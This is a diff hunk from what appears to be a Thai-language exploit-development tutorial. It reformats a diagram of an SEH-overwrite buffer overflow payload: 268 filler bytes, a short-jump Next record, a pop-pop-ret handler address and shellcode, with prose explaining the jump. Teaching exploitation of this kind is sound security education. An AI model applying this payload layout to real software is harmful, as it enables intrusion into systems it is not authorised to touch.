@@ -236,13 +236,13 @@ esp+0x4 | ExceptionRecord
 
 4 bytes ก็พอครับ เพราะเราแค่ใส่ `jmp short` (2 bytes) เพื่อกระโดดข้าม `Handler` ไปหา shellcode ที่วางต่อท้ายไว้
 
-```stack title="Payload"
-line | "A" x 268
-* Next | eb 06 90 90 | `jmp short +6 ; nop ; nop` ข้าม Handler ไป
-! Handler | 0x00401412 | `pop ecx ; pop ecx ; ret`
-+ +0x8 | shellcode | `jmp` มาลงตรงนี้
-...
-| "C" ยาว ๆ | จนทะลุ Stack
+```payload word=4 title="Payload"
+mark: 268 = SEH Record
+"A" * 268 | `line` ไปจนถึง SEH Record #dim
+eb 06 90 90 | Next: `jmp short +6` ข้าม Handler ไป #gold
+p32(0x00401412) | Handler: `pop ecx ; pop ecx ; ret` #red
+shellcode[124] | `jmp` มาลงตรงนี้ #green
+"C" * 16 | ต่อด้วย "C" ยาว ๆ จนทะลุ Stack #dim
 ```
 
 `eb 06` คือ `jmp` ไปข้างหน้า 6 bytes นับจากท้ายคำสั่ง ซึ่งก็คือข้าม `nop` 2 ตัว กับ `Handler` อีก 4 bytes พอดีครับ
